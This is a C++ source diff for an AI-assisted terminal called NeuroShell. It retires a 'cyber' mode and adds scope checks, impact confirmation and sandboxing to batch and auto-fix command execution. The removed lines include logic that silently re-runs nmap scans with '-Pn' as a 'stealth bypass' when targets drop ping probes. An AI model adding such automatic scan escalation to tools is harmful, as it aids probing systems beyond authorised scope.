+        } rawSuspend(terminal, isInteractive);
         PlatformProcessRunner::ExecResult execRes = PlatformProcessRunner::Execute(
             commandToRun,
             [this](const std::string& line) { return dlpMasker.filter_stream(line); },
             sbxPtr,
-            isCyberTool);
-
-        // Auto-retry with -Pn if target drops ping probes
-        if (isCyberTool && originalCyberCmd.find("nmap") != std::string::npos &&
-            originalCyberCmd.find("-Pn") == std::string::npos &&
-            (execRes.output.find("blocking our ping probes") != std::string::npos ||
-             execRes.output.find("0 hosts up") != std::string::npos)) {
-            std::cout << "\n  " << C_YELLOW << "⚡ [Smart Retry] Target is dropping ICMP ping probes. Auto-engaging stealth bypass (-Pn)...\n\n" << C_RESET;
-            size_t nmapPos = originalCyberCmd.find("nmap");
-            if (nmapPos != std::string::npos) {
-                originalCyberCmd.insert(nmapPos + 4, " -Pn");
-            } else {
-                originalCyberCmd += " -Pn";
-            }
-            commandToRun = originalCyberCmd;
-#if defined(NEUROSHELL_PLATFORM_WINDOWS)
-            if (WSLBridge::ShouldRouteThroughWSL(commandToRun, isCyberEdition)) {
-                commandToRun = WSLBridge::WrapForWSL(commandToRun);
-            }
-#endif
-            execRes = PlatformProcessRunner::Execute(
-                commandToRun,
-                [this](const std::string& line) { return dlpMasker.filter_stream(line); },
-                sbxPtr,
-                isCyberTool);
-        }
-
-        // If cyber structured tool output was captured, format dynamically via IPC CyberFormatter
-        if (isCyberTool && !execRes.output.empty()) {
-            std::string formatted = ipcClient.FormatCyberOutput(originalCyberCmd, execRes.output);
-            if (!formatted.empty() && formatted != execRes.output) {
-                std::cout << formatted << "\n";
-            } else {
-                std::cout << execRes.output << "\n";
-            }
-        }
+            false,
+            translatedShell);
 
         // Sandbox application failure surfaces as exit 90+step (fail-closed).
         if (sbxPtr && execRes.exitCode >= 90 + neuroshell::SBX_ERR_NNP &&
@@ -5454,13 +6206,19 @@ public:
         streamRecorder.record_input(commandToRun);
         streamRecorder.record_output(execRes.output);
         shmRing.write_message("{\"event\":\"command_executed\",\"cmd\":\"" + commandToRun + "\"}");
+        ipcClient.RecordTranslation(
+            wasAiTranslated ? effectiveInput : "",
+            commandToRun,
+            tabs[activeTabIdx].cwd,
+            translatedShell.empty() ? PlatformProcessRunner::TranslationShell() : translatedShell,
+            execRes.exitCode);
 
         // Smart Error Shield (Local Pattern + Python AST / LLM Diagnosis via IPC)
         if (execRes.exitCode != 0) {
-            SmartErrorShield::ErrorReport errRep = errorShield.Analyze(execRes.output, execRes.exitCode, commandToRun);
-            if (!errRep.hasError || errRep.autoFixCmd.empty()) {
+            SmartErrorShield::ErrorReport errRep = errorShield.Analyze(execRes.output, execRes.exitCode, originalCyberCmd);
+            if (autoFixDepth == 0 && (!errRep.hasError || errRep.autoFixCmd.empty())) {
                 // Query Python IPC Error Diagnoser
-                NeuroShell::IPC::DiagnosticResult diag = ipcClient.DiagnoseError(commandToRun, execRes.output, execRes.exitCode, fs::current_path().string());
+                NeuroShell::IPC::DiagnosticResult diag = ipcClient.DiagnoseError(originalCyberCmd, execRes.output, execRes.exitCode, fs::current_path().string());
                 if (diag.success && !diag.auto_fix.empty()) {
                     errRep.hasError = true;
                     errRep.category = diag.category;
@@ -5468,15 +6226,27 @@ public:
                     errRep.autoFixCmd = diag.auto_fix;
                 }
             }
+            if (autoFixDepth > 0 || errRep.autoFixCmd == originalCyberCmd) {
+                errRep.autoFixCmd.clear();
+            }
 
             if (errRep.hasError) {
                 errorShield.RenderErrorCard(errRep);
 
-                if (!errRep.autoFixCmd.empty() && isInteractive) {
+                if (autoFixDepth == 0 && !errRep.autoFixCmd.empty() && isInteractive) {
                     KeyEvent keyEv = terminal.ReadKey();
                     if (keyEv.ch == 'y' || keyEv.ch == 'Y') {
+                        std::string fixScopeReason;
+                        if (!BlastRadiusGate(errRep.autoFixCmd)) {
+                            std::cout << "  " << C_YELLOW << "◼ Auto-fix aborted — nothing was executed." << C_RESET << "\n\n";
+                            return;
+                        }
+                        if (!ValidateCommandScope(errRep.autoFixCmd, fixScopeReason)) {
+                            std::cout << "\n  " << C_RED << "Auto-fix blocked: " << fixScopeReason << C_RESET << "\n";
+                            return;
+                        }
                         std::cout << "  " << C_GREEN << "⚡ Applying Auto-Fix: " << C_BOLD << C_WHITE << errRep.autoFixCmd << C_RESET << "\n\n";
-                        ExecuteCommand(errRep.autoFixCmd, isInteractive);
+                        ExecuteShellOrRequest(errRep.autoFixCmd, isInteractive, autoFixDepth + 1);
                     }
                 }
             }
@@ -5485,15 +6255,29 @@ public:
 
     void Run() {
         PrintBanner();
+        for (int attempt = 0; attempt < 5 && !sessionKnown; ++attempt) {
+            auto syncState = ipcClient.Session("", 150);
+            if (syncState.success) {
+                ApplySession(syncState);
+                break;
+            }
+            std::this_thread::sleep_for(std::chrono::milliseconds(80));
+        }
 
         while (!shouldExit) {
+            if (!sessionKnown) {
+                auto syncState = ipcClient.Session("", 250);
+                if (syncState.success) {
+                    ApplySession(syncState);
+                }
+            }
             RenderTabBar();
 
             std::string cwd = fs::current_path().string();
             std::string branch = GetGitBranch();
             std::string branchTag = branch.empty() ? "" : (" (" + std::string(C_MAGENTA) + branch + std::string(C_MUTED) + ")");
             std::string promptColor = isCyberEdition ? C_GREEN : C_CYAN;
-            std::string editionTag = isCyberEdition ? (std::string(C_BOLD) + C_GREEN + "[CYBER] " + C_RESET) : "";
+            std::string editionTag = isCyberEdition ? (std::string(C_BOLD) + C_GREEN + "[SCOPED] " + C_RESET) : "";
             std::string prompt = std::string(promptColor) + "⌬ " + editionTag + C_MUTED + cwd + branchTag + " " + std::string(promptColor) + "❯" + C_RESET + " ";
             std::string input = ReadLine(prompt);
 
@@ -5570,14 +6354,187 @@ void NeuroShellPosixSignalHandler(int sig, siginfo_t* info, void* /*ucontext*/) 
 }
 #endif
 
-int main(int argc, char* argv[]) {
+// Batch execution deliberately has no interactive host, history, shared-memory
+// ownership, update checks or terminal-mode changes. Translation is on demand.
+static int RunBatchCommand(const std::string& input, const std::string& shell, bool cyberMode) {
+    std::string command = input;
+    std::string selectedShell = shell;
+    bool translated = false;
+    if (input.find_first_not_of(" \t\r\n") == std::string::npos) return 2;
+    if (shell.empty() && EnterpriseTerminalHost::IsLocalShortcut(input)) {
+        std::cerr << "This shortcut belongs in the interactive NeuroShell prompt. "
+                     "For batch use, select --feature run <file> or --slash <command> as appropriate.\n";
+        return 2;
+    }
+    NeuroShell::IPC::NeuroIPCClient ipc;
+    if (!NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipc, 25)) {
+        std::cerr << "Scope service unavailable; nothing executed.\n";
+        return 2;
+    }
+    auto session = ipc.Session();
+    if (!session.success) { std::cerr << session.error << "\n"; return 2; }
+    if (shell.empty() && EnterpriseTerminalHost::IsNaturalLanguageQuery(input)) {
+        const auto result = ipc.Translate(input, fs::current_path().string(), cyberMode ? "cyber" : session.edition,
+                                          PlatformProcessRunner::TranslationShell());
+        if (!result.success || result.command.empty() ||
+            (result.risk_level != "SAFE" && result.risk_level != "CAUTION" && result.risk_level != "DANGER")) {
+            std::cerr << "Request unresolved; nothing executed. " << result.explanation << "\n";
+            return 2;
+        }
+        if (result.needs_confirmation || result.is_destructive || result.risk_level == "DANGER" || result.confidence < .9) {
+            std::cerr << "Request needs interactive confirmation; nothing executed.\n";
+            return 3;
+        }
+        command = result.command;
+        selectedShell = result.shell;
+        translated = true;
+    }
+    const char* disabled = std::getenv("NEUROSHELL_NO_BLAST_GUARD");
+    if (!(disabled && *disabled && std::string(disabled) != "0") &&
+        neuroshell::BlastRadiusAnalyzer().Analyze(command, fs::current_path().string()).NeedsConfirmation()) {
+        std::cerr << "Command needs interactive impact confirmation; nothing executed.\n";
+        return 3;
+    }
+    neuroshell::PreparedSandbox prepared;
+    const neuroshell::PreparedSandbox* sandbox = nullptr;
+    neuroshell::SandboxMode mode = neuroshell::SandboxMode::Project;
+    const char* configured = std::getenv("NEUROSHELL_SANDBOX");
+    if (configured) neuroshell::ParseSandboxMode(configured, mode);
+    if (neuroshell::ShouldSandbox(mode, translated, false)) {
+        neuroshell::SandboxSpec spec;
+        spec.enabled = true;
+        spec.project_dir = fs::current_path().string();
+        spec.rw_paths.push_back("/tmp");
+        prepared = neuroshell::PreparedSandbox::Prepare(spec);
+        if (prepared.landlock_available) {
+            sandbox = &prepared;
+        } else if (mode == neuroshell::SandboxMode::Strict) {
+            std::cerr << "Kernel sandbox (strict mode) is unavailable on this platform; nothing executed.\n";
+            return 2;
+        }
+    }
+    auto scope = ipc.CheckScope(command, cyberMode);
+    if (!scope.success || !scope.allowed) {
+        std::cerr << "Command blocked: " << (scope.success ? scope.reason : scope.error) << "\n";
+        return 2;
+    }
+    neuroshell::DLPMasker masker;
+    auto result = PlatformProcessRunner::Execute(command,
+        [&](const std::string& line) { return masker.filter_stream(line); }, sandbox, false,
+        selectedShell.empty() ? PlatformProcessRunner::TranslationShell() : selectedShell);
+    return result.exitCode;
+}
+
+int NeuroShellMain(int argc, char* argv[]) {
+    if (argc == 2 && (std::string(argv[1]) == "--status" || std::string(argv[1]) == "--doctor")) {
+        EnterpriseTerminalHost host(false);
+        return host.ShowLocalInformation("status") ? 0 : 1;
+    }
+    if (argc == 3 && std::string(argv[1]) == "--slash") {
+        if (EnterpriseTerminalHost::IsRetiredPythonPlugin(argv[2])) {
+            std::cerr << "Legacy Python plugins are retired. No plugin was loaded or trust record changed.\n";
+            return 2;
+        }
+        if (EnterpriseTerminalHost::IsRetiredSchedule(argv[2])) {
+            std::cerr << "Natural-language scheduling is retired. No task was installed or changed.\n";
+            return 2;
+        }
+        if (EnterpriseTerminalHost::IsRetiredAuxiliaryAPI(argv[2])) {
+            std::cerr << "The auxiliary HTTP API is retired. No server was started or changed.\n";
+            return 2;
+        }
+        const auto information = EnterpriseTerminalHost::LocalInformationCommand(argv[2]);
+        if (!information.empty()) {
+            EnterpriseTerminalHost host(false);
+            return host.ShowLocalInformation(information) ? 0 : 1;
+        }
+    }
+
+    if (argc >= 2 && (std::string(argv[1]) == "--session" || std::string(argv[1]) == "--check-scope")) {
+        bool check = std::string(argv[1]) == "--check-scope";
+        if ((check && argc != 3) || (!check && argc != 2 && argc != 3)) {
+            std::cerr << "Usage: --session [standard|cyber] or --check-scope <command>\n"; return 2;
+        }
+        NeuroShell::IPC::NeuroIPCClient ipc;
+        if (!NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipc)) return 1;
+        auto state = check ? ipc.CheckScope(argv[2]) : ipc.Session(argc == 3 ? argv[2] : "");
+        if (!state.success) { std::cerr << state.error << "\n"; return 1; }
+        std::cout << state.edition << "\n";
+        if (check) { std::cout << state.reason << "\n"; return state.allowed ? 0 : 3; }
+        std::cout << "Scope guard: " << (state.scopeEnabled ? "enabled" : "disabled") << "\n";
+        for (const auto& target : state.targets) std::cout << target << "\n";
+        if (state.targets.empty()) std::cout << "No targets authorized\n";
+        return 0;
+    }
+    if (argc >= 2 && std::string(argv[1]) == "--settings") {
+        if (argc != 2 && argc != 4) { std::cerr << "Usage: --settings [provider model]\n"; return 2; }
+        NeuroShell::IPC::NeuroIPCClient ipc;
+        if (!NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipc)) return 1;
+        auto state = ipc.Settings();
+        if (argc == 4 && state.success) state = ipc.Settings(argv[2], argv[3], "", state.revision);
+        if (!state.success) { std::cerr << state.error << "\n"; return 1; }
+        std::cout << state.provider << "\n" << state.model << "\n";
+        return 0;
+    }
+    if (argc >= 2 && std::string(argv[1]) == "--slash") {
+        if (argc != 3) { std::cerr << "--slash requires one quoted slash command\n"; return 2; }
+        NeuroShell::IPC::NeuroIPCClient ipc;
+        if (!NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipc)) {
+            std::cerr << "Python command service is unavailable\n"; return 1;
+        }
+        auto result = ipc.ExecuteSlash(argv[2], NeuroShell::Python::Utf8(fs::current_path()));
+        std::cout << result.output;
+        if (!result.success) std::cerr << result.error << "\n";
+        if (result.success && !result.handled) std::cerr << "Unrecognized slash command\n";
+        return result.success && result.handled ? 0 : 2;
+    }
+    if (argc >= 2 && std::string(argv[1]) == "--feature") {
+        if (argc < 3) { std::cerr << "--feature requires a feature name (use --feature list)\n"; return 2; }
+        std::vector<std::string> args;
+        for (int i = 3; i < argc; ++i) args.emplace_back(argv[i]);
+        return RunPythonFeature(argv[2], args).exitCode;
+    }
     bool cyberMode = false;
+    int cmdFlagIdx = -1;
+    std::string selectedShell;
     for (int i = 1; i < argc; ++i) {
         std::string a = argv[i];
         if (a == "--cyber" || a == "-cyber") {
-            cyberMode = true;
+            std::cerr << "Cyber automation is retired.\n";
+            return 2;
+        } else if ((a == "-c" || a == "--command" || a == "/c") && cmdFlagIdx < 0) {
+            cmdFlagIdx = i;
+            break; // Everything after -c is script text, including option-like words.
+        } else if (a == "--shell") {
+            if (i + 1 >= argc) { std::cerr << "--shell requires an interpreter\n"; return 2; }
+            selectedShell = argv[++i];
+        } else if (!a.empty() && a.front() == '-') {
+            // Dispatch-only flags below are singletons. An unknown option must
+            // never fall through into interactive startup or launch a daemon.
+            const bool singleton = argc == 2 && i == 1 &&
+                (a == "--help" || a == "-h" || a == "--version" || a == "-v" || a == "--update");
+            if (!singleton) {
+                std::cerr << "Unknown or misplaced option: " << a << ". Use --help for usage.\n";
+                return 2;
+            }
         }
     }
+    if (!selectedShell.empty() && cmdFlagIdx < 0) {
+        std::cerr << "--shell requires -c <command>\n";
+        return 2;
+    }
+
+    if (cmdFlagIdx > 0 && cmdFlagIdx + 1 < argc) {
+        std::string fullCmd;
+        for (int i = cmdFlagIdx + 1; i < argc; ++i) {
+            std::string a = argv[i];
+            if (!fullCmd.empty()) fullCmd += " ";
+            fullCmd += a;
+        }
+        return RunBatchCommand(fullCmd, selectedShell, cyberMode);
+    }
+    if (cmdFlagIdx > 0) { std::cerr << "-c requires a command\n"; return 2; }
+    if (!selectedShell.empty()) { std::cerr << "--shell is supported with -c\n"; return 2; }
 
     if (argc >= 2) {
         std::string arg1 = argv[1];
@@ -5586,33 +6543,29 @@ int main(int argc, char* argv[]) {
             std::cout << "Copyright (c) 2024-2026 Abneesh Singh. All rights reserved.\n";
             return 0;
         }
-        if ((arg1 == "-c" || arg1 == "--command" || arg1 == "/c") && argc >= 3) {
-            std::string cmd = argv[2];
-            for (int i = 3; i < argc; ++i) {
-                cmd += " ";
-                cmd += argv[i];
-            }
-            EnterpriseTerminalHost host;
-            if (cyberMode) host.SetCyberMode(true);
-            host.ExecuteCommand(cmd, false);
-            return 0;
-        }
         if (arg1 == "update" || arg1 == "--update") {
             EnterpriseTerminalHost host;
             host.HandleSlashUpdate();
             return 0;
         }
         if (arg1 == "--help" || arg1 == "-h" || arg1 == "help") {
-            std::cout << "⌬ NeuroShell v" << NEUROSHELL_VERSION << " — Tier-1 Enterprise Flagship AI Terminal\n\n";
+            std::cout << "⌬ NeuroShell v" << NEUROSHELL_VERSION << " — Local-first developer terminal\n\n";
             std::cout << "Usage: neuroshell [options] [command]\n\n";
+            std::cout << "  -c <script/request> Execute once; return child status (2 unresolved, 3 confirmation needed)\n";
+            std::cout << "  --shell <path/name> With -c, execute literal script in this interpreter\n";
             std::cout << "Options:\n";
-            std::cout << "  --cyber           Launch directly in NeuroShell Cyber Edition\n";
+            std::cout << "  -c <command>      Execute command(s) non-interactively and exit\n";
             std::cout << "  init zsh          Output Zsh semantic shell integration\n";
             std::cout << "  init bash         Output Bash semantic shell integration\n";
             std::cout << "  init fish         Output Fish semantic shell integration\n";
             std::cout << "  update            Check and download latest in-place update\n";
             std::cout << "  --version, -v     Display release version and build info\n";
             std::cout << "  --help, -h        Display this help directory\n";
+            std::cout << "  --status, --doctor Bounded diagnostics without starting services\n";
+            std::cout << "  --slash <command> Run a supported slash command (quote arguments)\n";
+            std::cout << "  --feature <name>  Invoke a Python feature; --feature list shows supported entries\n";
+            EnterpriseTerminalHost host(false);
+            host.ShowLocalInformation("help");
             return 0;
         }
         if (arg1 == "init" && argc >= 3) {
@@ -5650,4 +6603,29 @@ int main(int argc, char* argv[]) {
     }
     host.Run();
     return 0;
+}
+
+int main(int argc, char* argv[]) {
+#if defined(NEUROSHELL_PLATFORM_WINDOWS)
+    // The CRT's narrow argv uses the active ANSI code page and loses Unicode.
+    int count = 0;
+    LPWSTR* wideArgs = CommandLineToArgvW(GetCommandLineW(), &count);
+    if (!wideArgs) return 2;
+    std::vector<std::string> utf8;
+    for (int i = 0; i < count; ++i) {
+        int bytes = WideCharToMultiByte(CP_UTF8, 0, wideArgs[i], -1, nullptr, 0, nullptr, nullptr);
+        std::string arg(static_cast<size_t>(bytes), '\0');
+        WideCharToMultiByte(CP_UTF8, 0, wideArgs[i], -1, arg.data(), bytes, nullptr, nullptr);
+        arg.pop_back();
+        utf8.push_back(std::move(arg));
+    }
+    LocalFree(wideArgs);
+    std::vector<char*> args;
+    for (auto& arg : utf8) args.push_back(arg.data());
+    args.push_back(nullptr);
+    (void)argc; (void)argv;
+    return NeuroShellMain(count, args.data());
+#else
+    return NeuroShellMain(argc, argv);
+#endif
 }
